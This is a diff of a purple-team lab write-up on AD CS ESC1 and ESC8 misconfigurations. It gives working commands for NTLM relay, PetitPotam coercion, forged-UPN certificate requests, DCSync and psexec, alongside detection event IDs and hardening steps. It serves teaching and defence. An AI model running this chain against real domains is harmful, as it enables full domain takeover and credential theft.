@@ -1,164 +1,237 @@
 # Attacking AD CS — ESC1 & ESC8 (Lab Writeup)
 
-A full attack-to-defense walkthrough of two classic **Active Directory Certificate Services (AD CS)** misconfigurations, carried out end-to-end in an **isolated lab**. The goal is not just to exploit, but to show — for each weakness — how to **detect** it and how to **fix** it (a purple-team approach).
+A full **audit → exploitation → hardening** walkthrough of two classic **Active Directory Certificate Services (AD CS)** misconfigurations, carried out end-to-end in an **isolated lab**. For each weakness the writeup shows the attack, the operational problems met along the way, how to **detect** it (Blue Team event IDs) and how to **fix** it — with a before/after re-scan proving the fix.
 
-> ⚠️ **Scope & ethics.** This was performed on a self-built, network-isolated lab with no connectivity to any production or third-party system. All identifiers below (domain, hostnames, accounts, templates) are **generic placeholders**. No real credentials, certificates or password hashes are published.
+> ⚠️ **Scope & ethics.** Performed on a self-built, host-only isolated lab with no connectivity to any production or third-party system. All identifiers below (domain, CA, hostnames, accounts, IPs, templates, hashes) are **generic placeholders or redacted**. No real credentials, certificates or password hashes are published.
 
 ---
 
 ## 1. Why AD CS matters
 
-AD CS is the PKI role in Windows Server: it issues the certificates used for user/machine authentication, encryption and code signing. Because it is deeply integrated with Active Directory, a single poorly-restricted **certificate template** or **enrollment service** can let an ordinary domain user obtain an authentication certificate for a privileged account — and from there, take over the whole domain. These weaknesses, catalogued by SpecterOps as **ESC1–ESC8**, are configuration issues (not software bugs), so they are fixed by auditing and hardening rather than by patching.
+AD CS is the PKI role in Windows Server: it issues the X.509 certificates used to authenticate machines and users to the domain controller through the Kerberos **PKINIT** extension. When certificate-template permissions or the web enrollment interface are misconfigured, a user with **no privileges** can obtain a certificate in the name of a domain admin or a domain controller — leading to full forest compromise. These issues (catalogued by SpecterOps as **ESC1–ESC8**) are configuration problems, not software bugs, so they are fixed by auditing and hardening rather than patching.
 
-Two scenarios are covered here:
-
-- **ESC1** — a template that lets the requester supply an arbitrary subject.
-- **ESC8** — NTLM relay to the CA's HTTP Web Enrollment endpoint.
+Two scenarios are covered: **ESC8** (NTLM relay to HTTP Web Enrollment) and **ESC1** (requester-supplied SAN).
 
 ---
 
 ## 2. Lab setup
 
-A small isolated Active Directory domain (`CORP.LOCAL`), host-only network, no internet:
+Isolated host-only segment, DNS pointing only at the DC (so Kerberos/LDAP/RPC resolve correctly):
 
-| Host | Role |
-|------|------|
-| `DC01` | Domain controller (AD DS, KDC) |
-| `CA01` | Enterprise CA with the **Web Enrollment** role installed over HTTP |
-| `CLIENT01` | Domain-joined workstation |
-| Attacker | Linux box with Certipy, Impacket, a coercion tool and BloodHound |
+| Host | Role | Placeholder IP |
+|------|------|----------------|
+| `DC01` | Domain controller — AD DS, DNS, KDC, DC certificate | `<DC_IP>` |
+| `CA01` | Enterprise Root CA (`CORP-CA01-CA`) + IIS **Web Enrollment over HTTP** | `<CA_IP>` |
+| Attacker | Linux box — Certipy-AD, PetitPotam, Impacket | `<ATTACKER_IP>` |
 
-The starting point is a **standard domain user** (member of `Domain Users` only) — no prior privileges.
+Domain: `CORP.LOCAL`. Starting point: a **standard domain user** (`lowpriv`, member of `Domain Users` only — no privileges).
 
-**Tools:** [Certipy](https://github.com/ly4k/Certipy), [Impacket](https://github.com/fortra/impacket), a coercion utility (MS-EFSRPC), [BloodHound](https://github.com/SpecterOps/BloodHound).
+**Prep that makes PKINIT work:** on the DC, `gpupdate /force` + `certutil -pulse` so it auto-enrolls its **Domain Controller** machine certificate — a precondition for the KDC to accept certificate authentication.
+
+**Tools:** [Certipy-AD](https://github.com/ly4k/Certipy) v5.x, [PetitPotam](https://github.com/topotam/PetitPotam), [Impacket](https://github.com/fortra/impacket).
 
 ---
 
 ## 3. Background concepts
 
-- **PKINIT** — Kerberos extension (RFC 4556) that lets a client authenticate with a certificate carrying the *Client Authentication* EKU; the KDC returns a TGT for the identity in the certificate. This is what turns a fraudulently-obtained certificate into an authenticated session without ever knowing the password.
-- **UnPAC-the-hash** — a successful PKINIT exchange returns, inside the PAC, data that allows recovering the account's NT hash. Certipy's `auth` command does this, producing a hash usable for Pass-the-Hash / DCSync.
-- **DCSync** — abuses the AD replication API (MS-DRSR) to ask a DC to replicate secrets. Domain controller machine accounts natively hold replication rights.
+- **PKINIT** (RFC 4556) — a client authenticates with a certificate carrying the *Client Authentication* EKU; the KDC returns a TGT for the identity in the cert. This turns a fraudulently-obtained certificate into an authenticated session with no password.
+- **UnPAC-the-hash** — a successful PKINIT exchange lets you recover the account's NT hash (Certipy `auth` retrieves it via a U2U request). The hash is then usable for Pass-the-Hash / DCSync.
+- **DCSync** — abuses the AD replication API (MS-DRSR, `DS-Replication-Get-Changes-All`) to ask a DC to replicate secrets. DC machine accounts natively hold this right.
 
 ---
 
-## 4. Enumeration
+## 4. Enumeration (audit the PKI)
 
-From the attacker box, authenticated only as the low-privilege user, enumerate vulnerable templates and CA configuration:
+From the attacker box, as the low-privilege user:
 
 ```bash
-certipy find -u lowpriv@CORP.LOCAL -p '<password>' -dc-ip <DC_IP> \
+certipy-ad find -u 'lowpriv@CORP.LOCAL' -p '<password>' -dc-ip <DC_IP> \
   -vulnerable -stdout
 ```
 
-The output flags two problems:
+The CA configuration immediately flags **ESC8**:
 
-- A template enrollable by `Domain Users`, with **"Supply in the request"** subject and a Client Authentication EKU → **ESC1**.
-- The CA exposes **Web Enrollment over HTTP** with no Extended Protection → **ESC8**.
+```
+Certificate Authorities
+  CA Name                         : CORP-CA01-CA
+  Web Enrollment
+    HTTP
+      Enabled                     : True          <-- unencrypted enrollment
+    HTTPS
+      Enabled                     : False
+  Request Disposition             : Issue         <-- auto-issues
+  Enrollment Rights               : CORP.LOCAL\Authenticated Users
+  [!] Vulnerabilities
+    ESC8                          : Web Enrollment is enabled over HTTP.
+```
+
+> The CA exposes Web Enrollment over **HTTP** and auto-issues certificates to any authenticated user → **ESC8**.
 
 ---
 
-## 5. ESC1 — subject impersonation
+## 5. ESC8 — NTLM relay to Web Enrollment
 
-The vulnerable template lets the requester choose the subject. Request a certificate as the low-privilege user but specify a **privileged account** as the UPN:
+The attack relays an NTLM authentication to the CA's HTTP endpoint (`/certsrv/certfnsh.asp`) to obtain a certificate for a coerced machine account — here the **DC machine account** `DC01$`.
 
-```bash
-certipy req -u lowpriv@CORP.LOCAL -p '<password>' -dc-ip <DC_IP> \
-  -target <CA_IP> -ca <CA_NAME> -template <VULN_TEMPLATE> \
-  -upn administrator@CORP.LOCAL
-```
-
-Then use the resulting certificate to authenticate via PKINIT and recover the account's NT hash:
+**5.1 — Start the relay** (terminal 1):
 
 ```bash
-certipy auth -pfx administrator.pfx -dc-ip <DC_IP>
+certipy-ad relay -target http://<CA_IP>/certsrv/certfnsh.asp \
+  -template DomainController -timeout 30
 ```
 
-**Result:** a valid NT hash for the privileged account (`<NT_HASH redacted>`), obtained from a single standard domain account. That hash can then be used for Pass-the-Hash to prove access on `DC01`.
+`-timeout 30` avoids an HTTP timeout while the CA generates the key pair.
+
+**5.2 — Coerce the DC** into authenticating to the attacker (terminal 2), via MS-EFSRPC:
+
+```bash
+python3 PetitPotam.py -u lowpriv -p '<password>' -d CORP.LOCAL \
+  <ATTACKER_IP> <DC_IP>
+```
+
+PetitPotam calls `EfsRpcEncryptFileSrv` (falls back to an unpatched function if `EfsRpcOpenFileRaw` is patched). The relay intercepts `CORP\DC01$`, relays it to the CA, and saves the cert:
+
+```
+[*] (SMB): Authenticating connection from CORP/DC01$ against http://<CA_IP> SUCCEED
+[*] Requesting certificate for 'CORP\DC01$' based on the template 'DomainController'
+[*] Certificate issued with request ID 4
+[*] Saving certificate and private key to 'dc01.pfx'
+```
+
+**5.3 — PKINIT → NT hash of `DC01$`** (sync clock first, see troubleshooting):
+
+```bash
+ntpdate -u <DC_IP> && certipy-ad auth -pfx dc01.pfx -dc-ip <DC_IP>
+# [*] Got hash for 'dc01$@CORP.LOCAL': <redacted>:<redacted>
+```
+
+**5.4 — DCSync + Pass-the-Hash.** `DC01$` holds replication rights, so dump a privileged account, then open a SYSTEM shell:
+
+```bash
+impacket-secretsdump -hashes :<DC01$_NT_hash> 'CORP.LOCAL/DC01$@<DC_IP>' \
+  -just-dc-user administrator
+# administrator:500:<redacted>:<redacted>:::   (+ AES Kerberos keys)
+
+impacket-psexec -hashes :<administrator_NT_hash> 'CORP.LOCAL/administrator@<DC_IP>'
+# C:\Windows\system32> whoami  ->  nt authority\system
+```
+
+> **Result:** full `NT AUTHORITY\SYSTEM` control of the DC, starting from one unprivileged account and **without ever knowing the admin password**.
 
 ---
 
-## 6. ESC8 — NTLM relay to Web Enrollment
+## 6. ESC1 — requester-supplied SAN
 
-Because Web Enrollment runs over HTTP without EPA, authentication can be relayed to it. Start a relay listener, then coerce the domain controller into authenticating to the attacker:
+ESC1 exists when a template: allows **Client Authentication**, does **not** require manager approval, is enrollable by a **broad group**, and lets the requester set the **Subject Alternative Name** (`ENROLLEE_SUPPLIES_SUBJECT`).
 
-```bash
-# Terminal 1 — relay to the Web Enrollment endpoint
-certipy relay -target http://<CA_IP> -template DomainController
+**6.1 — How the misconfig arises** (shown here so defenders recognize it), in `certtmpl.msc`:
+1. Duplicate the built-in **User** template → name it `VulnTemplate`.
+2. *Subject Name* tab → select **"Supply in the request"** (this is the dangerous setting).
+3. *Security* tab → grant **Authenticated Users** the *Enroll* permission.
+4. Publish it in `certsrv.msc` → *Certificate Templates → New → Certificate Template to Issue*.
 
-# Terminal 2 — coerce DC01 (MS-EFSRPC)
-<coercion-tool> -d CORP.LOCAL <attacker_ip> <dc_ip>
+**6.2 — Detection by audit.** A fresh `certipy-ad find -vulnerable` now flags both:
+
+```
+Template Name              : VulnTemplate
+Client Authentication      : True
+Enrollee Supplies Subject  : True
+Requires Manager Approval  : False
+Enrollable Principals      : CORP.LOCAL\Domain Users
+[!] Vulnerabilities
+  ESC1 : Enrollee supplies subject and template allows client authentication.
 ```
 
-The relay yields a certificate for the **DC machine account**, which is then turned into its NT hash the same way as ESC1:
+**6.3 — Exploit.** As `lowpriv`, request a cert that forges the admin UPN in the SAN, then authenticate:
 
 ```bash
-certipy auth -pfx dc01.pfx -dc-ip <DC_IP>
+certipy-ad req -u 'lowpriv@CORP.LOCAL' -p '<password>' -dc-ip <DC_IP> \
+  -target CA01.CORP.LOCAL -ca 'CORP-CA01-CA' \
+  -template 'VulnTemplate' -upn 'administrator@CORP.LOCAL'
+
+certipy-ad auth -pfx administrator.pfx -dc-ip <DC_IP>
+# [*] Got hash for 'administrator@CORP.LOCAL': <redacted>:<redacted>
 ```
+
+> The recovered NT hash is **identical** to the one from ESC8 — the admin account is compromised in a single request.
 
 ---
 
-## 7. Impact — DCSync
+## 7. Troubleshooting journal
 
-A domain controller's machine account natively holds replication rights, so its hash is directly usable for **DCSync** to dump domain secrets:
+Running this on real Windows Server surfaced several issues worth recording — some are also useful **detection cues** (e.g. repeated Kerberos clock-skew failures on the attacker side):
 
-```bash
-impacket-secretsdump 'CORP.LOCAL/dc01$@<DC_IP>' \
-  -hashes <redacted> -just-dc
+| Symptom | Cause | Fix |
+|---------|-------|-----|
+| `[Errno 98] Address already in use` (port 445) | A previous Certipy relay still bound 445 | `ss -tulpn \| grep -E ':80\|:445'` → `kill -9 <pid>` |
+| `Error during web certificate request: timed out` | Default HTTP timeout < key-gen time on the CA | Add `-timeout 30` to `certipy-ad relay` |
+| `KDC_ERR_PADATA_TYPE_NOSUPP` | DC had no DC machine certificate yet (PKINIT precondition) | `gpupdate /force` + `certutil -pulse` on the DC |
+| `KRB_AP_ERR_SKEW` (clock skew too great) | ~1 h offset between attacker and DC, beyond Kerberos' 5-min tolerance | `ntpdate -u <DC_IP>` |
+| `ERROR_DS_NAME_ERROR_NOT_FOUND` (DCSync) | Built-in admin account uses the **localized** name on a non-English server | Use the correct localized account name in `-just-dc-user` |
+| `ArgumentNotValid: Adcs-Web-Enrollement` | Typo in the PowerShell feature name | `Uninstall-WindowsFeature Adcs-Web-Enrollment` (one "l") |
+
+---
+
+## 8. Hardening & before/after verification
+
+**Fix ESC8** — remove HTTP Web Enrollment on the CA:
+
+```powershell
+Uninstall-WindowsFeature Adcs-Web-Enrollment
 ```
 
-**Result:** full domain compromise from a single unprivileged account — no software vulnerability, only configuration. For ethics, the `krbtgt` hash was **not** used to forge a Golden Ticket; only the risk is documented.
+> If Web Enrollment is genuinely needed, instead force **HTTPS** (IIS → *Require SSL*) and enable **Extended Protection for Authentication (EPA)** set to *Required* — this blocks relay of captured NTLM.
+
+**Fix ESC1** — remove the vulnerable template from the issued list in `certsrv.msc`, and switch the Subject Name from **"Supply in the request"** to **"Build from this Active Directory information"**. Also prefer manager approval + a restricted enrollment group.
+
+**Proof — re-scan after remediation:**
+
+```
+Web Enrollment
+  HTTP
+    Enabled                       : False     <-- ESC8 fixed
+Certificate Templates             : [!] Could not find any certificate templates   <-- ESC1 fixed
+```
+
+> Both vulnerabilities are gone; the attacks now fail.
 
 ---
 
-## 8. Detection
+## 9. Blue Team — detection (Event IDs)
 
-With AD CS and advanced auditing enabled on the CA and DC:
-
-| Host | Event ID | Detection idea |
-|------|----------|----------------|
-| CA | 4886 / 4887 | Certificate requested/issued where the SAN/UPN is a privileged account but the requester is a **different** account |
-| DC | 4768 | TGT issued via **certificate (PKINIT)** for a privileged or DC machine account, outside a known maintenance window |
-| CA / DC | 4624 (type 3) | Several network logons to the CA immediately followed by a 4886/4887 → relay pattern |
-| DC | 4662 | Replication-rights access (DS-Replication-Get-Changes) by a non-DC, non-backup account → DCSync |
+| Event ID | Log / Host | Indicator |
+|----------|-----------|-----------|
+| 4886 / 4887 | CertificationAuthority (CA) | Certificate request received/issued — alert when a `DomainController` cert or a SAN naming a **privileged** account is requested by a different account |
+| 4768 | Security (DC) | TGT issued with **certificate pre-auth** (`Pre-Auth Type: 16`) — a request for a DC machine account or admin from an unusual host signals PKINIT abuse |
+| 4624 (type 3) | CA / DC | Several network logons to the CA immediately followed by 4886/4887 → relay pattern |
+| 4662 | Security (DC) | Replication access (`DS-Replication-Get-Changes-All`) by a non-DC / non-backup account → DCSync |
+| 4697 / 7045 | Security / System (DC) | Install of a short-lived, randomly-named Windows service/exe → remote exec (PsExec-style) |
 
 ---
 
-## 9. Hardening
+## 10. General AD CS hygiene
 
-**ESC1 — fix the template:**
-- Subject name: switch **"Supply in the request"** → **"Build from this Active Directory information"**.
-- Require **CA manager approval** for issuance.
-- Remove broad enrollment rights (`Domain Users`); restrict to a dedicated, named group.
-
-**ESC8 — fix Web Enrollment:**
-- Remove the Web Enrollment role if it is not strictly needed, **or**
-- Force **HTTPS** and enable **Extended Protection for Authentication (EPA)**, which blocks relay of captured NTLM.
-
-**General AD CS hygiene:**
-- Audit all templates regularly for the "subject-supplied + auth EKU + broad enrollment" combination.
+- Audit all templates regularly for the "subject-supplied + auth EKU + broad enrollment + no approval" combination.
 - Disable NTLM where possible; at minimum enforce SMB signing and EPA on CA web services.
-- Restrict and monitor replication rights (DS-Replication-Get-Changes / -All).
-- Rotate the `krbtgt` password, especially after any suspected AD CS / DCSync incident.
+- Restrict and monitor replication rights to DCs and legitimate service accounts only.
+- Rotate the `krbtgt` password, especially after any suspected AD CS / DCSync incident. *(In this lab the krbtgt hash was intentionally **not** used to forge a Golden Ticket — only the risk is documented.)*
 - Feed the detection rules above into the SIEM and test them with periodic purple-team exercises.
 
-Verification after each fix: re-run `certipy find -vulnerable` (the template should no longer be flagged) and re-attempt the relay (it should fail).
-
 ---
 
-## 10. Takeaways
+## 11. Takeaways
 
-- The whole chain needed **zero initial privilege** — just one `Domain Users` account.
+- The whole chain needed **zero initial privilege** — one `Domain Users` account.
 - No exploit, no CVE: only misconfigurations that are common on legacy or un-audited CAs.
-- The chain runs in **minutes**, so detection has to fire on the *first* abnormal certificate request, not afterwards.
-- Every offensive step here maps to a concrete, cheap defensive control.
+- ESC1 and ESC8 reach the **same** admin hash — two independent paths to the same compromise.
+- The chain runs in **minutes**, so detection must fire on the *first* abnormal certificate request.
+- Every offensive step maps to a concrete, cheap defensive control, verified by an after-scan.
 
 ---
 
 ## References
 
 - W. Schroeder & L. Christensen, *Certified Pre-Owned: Abusing Active Directory Certificate Services*, SpecterOps, 2021.
-- Microsoft, *Active Directory Certificate Services Overview*, Microsoft Learn.
+- Microsoft, *AD CS Overview*, Microsoft Learn.
 - MITRE ATT&CK: [T1649](https://attack.mitre.org/techniques/T1649/), [T1003.006](https://attack.mitre.org/techniques/T1003/006/), [T1187](https://attack.mitre.org/techniques/T1187/).
-- Certipy — https://github.com/ly4k/Certipy
-- Impacket — https://github.com/fortra/impacket
+- Certipy — https://github.com/ly4k/Certipy · Impacket — https://github.com/fortra/impacket · PetitPotam — https://github.com/topotam/PetitPotam
